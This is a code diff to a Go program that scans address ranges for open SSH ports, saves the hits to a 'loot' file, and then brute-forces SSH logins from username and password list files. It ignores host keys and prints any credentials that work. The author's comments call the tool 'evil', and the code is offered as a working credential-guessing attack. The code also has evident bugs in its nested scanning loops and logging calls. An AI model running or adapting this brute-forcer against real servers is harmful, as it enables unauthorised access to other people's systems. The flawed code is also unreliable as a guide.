@@ -1,6 +1,7 @@
 package main
 
 import (
+	"bufio"
 	_ "bufio"
 	"errors"
 	"fmt"
@@ -11,6 +12,7 @@ import (
 	"time"
 
 	_ "github.com/stacktitan/ldapauth"
+	"golang.org/x/crypto/ssh"
 )
 
 // TIP <p>To run your code, right-click the code and select <b>Run</b>.</p> <p>Alternatively, click
@@ -57,6 +59,10 @@ var maxPort = 1024
 var sshPort = 22
 var RDPPort = 455
 
+var urlFilename = "loot/ips.txt"
+var userFilename = "lists/users.txt"
+var pwFilename = "lists/passwords.txt"
+
 func dumpDetails(ip string, port int, doneChan chan bool, file *os.File) {
 	_, err := net.DialTimeout("tcp", ip+":"+strconv.Itoa(port), time.Second)
 
@@ -82,11 +88,45 @@ func printUsage() {
 	URL should include hostname or ip with port number separated by colon 
  
 	Usage: 
-	  ` + os.Args[0] + ` <username> <pwlistfile> <url:port> 
+	  ` + os.Args[0] + ` <usernamefile> <pwlistfile> <url:port file> 
  
 	Example: 
-  		` + os.Args[0] + ` root passwords.txt example.com:22 
+  		` + os.Args[0] + ` users.txt passwords.txt ips.txt 
 	`)
+}
+
+func checkArgs() (string, string, string) {
+	if len(os.Args) != 4 {
+		log.Println("Incorrect number of arguments.")
+		printUsage()
+		os.Exit(1)
+	}
+
+	// Username, Password list filename, URL
+	// These are all files btw, because I am evil and I scrape info
+	return os.Args[1], os.Args[2], os.Args[3]
+}
+
+func testSSHAuth(url, username, password string, doneChan chan bool) {
+	sshConfig := &ssh.ClientConfig{
+		User: username,
+		Auth: []ssh.AuthMethod{
+			ssh.Password(password),
+		},
+		// Do not check server key
+		HostKeyCallback: ssh.InsecureIgnoreHostKey(),
+	}
+
+	_, err := ssh.Dial("tcp", url, sshConfig)
+	if err != nil {
+		log.Println(err)
+	} else {
+		log.Println("Success!\nUser: %s\nPassword: %s\n", username,
+			password)
+		os.Exit(0)
+	}
+
+	doneChan <- true
 }
 
 func main() {
@@ -202,7 +242,7 @@ func main() {
 	log.Println(portFile)
 	defer portFile.Close()*/
 
-	dumpFile, err := os.Create("loot/ips.txt")
+	dumpFile, err := os.Create(urlFilename)
 	if err != nil {
 		err := errorHandler(err)
 		if err != nil {
@@ -219,7 +259,9 @@ func main() {
 
 		for port := minPort; port <= maxPort; port++ {
 			//go testTCPConnection(fullIP, port, doneChannel, portFile) // <- Might not even need this anymore?
-			go dumpDetails(fullIP, port, doneChannel, dumpFile)
+			if port == sshPort {
+				go dumpDetails(fullIP, port, doneChannel, dumpFile)
+			}
 		}
 	}
 
@@ -232,6 +274,57 @@ func main() {
 
 	//TIP PT 2b. SSH/RDP into ports
 	// SSH
+	userFilename, pwFilename, urlFilename := checkArgs()
+
+	pwFile, err := os.Open(pwFilename)
+	if err != nil {
+		log.Fatal(err)
+	}
+	defer pwFile.Close()
+
+	userFile, err := os.Open(userFilename)
+	if err != nil {
+		log.Fatal(err)
+	}
+	defer userFile.Close()
+
+	// Technically we already have dump, but let's reopen it
+	urlFile, err := os.Open(urlFilename)
+	if err != nil {
+		log.Fatal(err)
+	}
+	defer urlFile.Close()
+
+	pwScanner := bufio.NewScanner(pwFile)
+	urlScanner := bufio.NewScanner(urlFile)
+	usrScanner := bufio.NewScanner(userFile)
+
+	doneChan := make(chan bool)
+	numThreads := 0
+	maxThreads := 3
+
+	// Nested for loop hell <3
+	// 0 clue if this will work
+	for urlScanner.Scan() {
+		numThreads++
+
+		url := urlScanner.Text()
+
+		for usrScanner.Scan() {
+			usr := usrScanner.Text()
+
+			for pwScanner.Scan() {
+				pw := pwScanner.Text()
+
+				go testSSHAuth(url, usr, pw, doneChan)
+
+				if numThreads > maxThreads {
+					<-doneChan
+					numThreads -= 1
+				}
+			}
+		}
+	}
 
 	// RDP or however you get into Windows
 	// Honestly I might just skip on out having it go to Windows idc
